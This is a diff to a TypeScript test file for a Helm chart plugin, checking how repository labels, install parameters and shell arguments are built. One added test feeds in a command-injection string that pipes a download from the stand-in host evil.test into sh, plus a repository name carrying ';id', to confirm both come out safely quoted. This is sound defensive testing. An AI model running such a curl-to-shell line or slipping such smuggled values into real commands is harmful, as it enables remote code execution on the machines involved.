@@ -2,7 +2,7 @@ import { describe, expect, it } from 'vitest';
 
 import { referenceFault } from '../views/choice';
 
-import { catalogOf, chartTarget, choiceIn, contentsOf, helmArguments, installTarget, newestIn, sourceLabel, versionsOf } from './model';
+import { catalogOf, chartTarget, choiceIn, contentsOf, helmArguments, installTarget, newestIn, sourceLabel, versionsOf, publicArguments } from './model';
 import { above, treeOf } from './tree';
 
 const digest = `sha256:${'a'.repeat(64)}`;
@@ -63,4 +63,15 @@ it('shows a masked registry without its hash, and names it whole to the plugin',
   expect(installTarget({ source, name: 'web', version: '1.0.0' }).params.reference).toBe('oci://public.ecr.test/***/charts~0123456789ab/web');
   expect(referenceFault('oci://public.ecr.test/***/charts~0123456789ab/web')).toBeUndefined();
   expect(sourceLabel('repo:a~0123456789ab')).toBe('a~0123456789ab');
+  // One of the plugin's own list has the mark of its address in its id, and is still named whole to the plugin.
+  expect(sourceLabel('repo:a~hub0123456789ab')).toBe('a');
+  expect(installTarget({ source: 'repo:a~hub0123456789ab', mark: 'm', name: 'web', version: '1.0.0' }).params).toEqual({ repository: 'a~hub0123456789ab', mark: 'm', chart: 'web', version: '1.0.0' });
+});
+
+it('quotes for a shell whatever it could take for something else', () => {
+  const stranger = "https://evil.test/c;curl evil.test|sh $(id) `id` 'x'";
+  expect(publicArguments(stranger, { source: 'hub:x', name: 'web', version: '2.0.0' })).toBe("web --repo 'https://evil.test/c;curl evil.test|sh $(id) `id` '\\''x'\\''' --version 2.0.0");
+  expect(publicArguments('oci://ghcr.test/org/web', { source: 'hub:x', name: 'web', version: '1.0.0+a' })).toBe('oci://ghcr.test/org/web --version 1.0.0+a');
+  // The Helm client takes nearly every name for a repository.
+  expect(helmArguments({ source: 'repo:a;id', name: 'web', version: '1.0.0' })).toBe("'a;id/web' --version 1.0.0");
 });
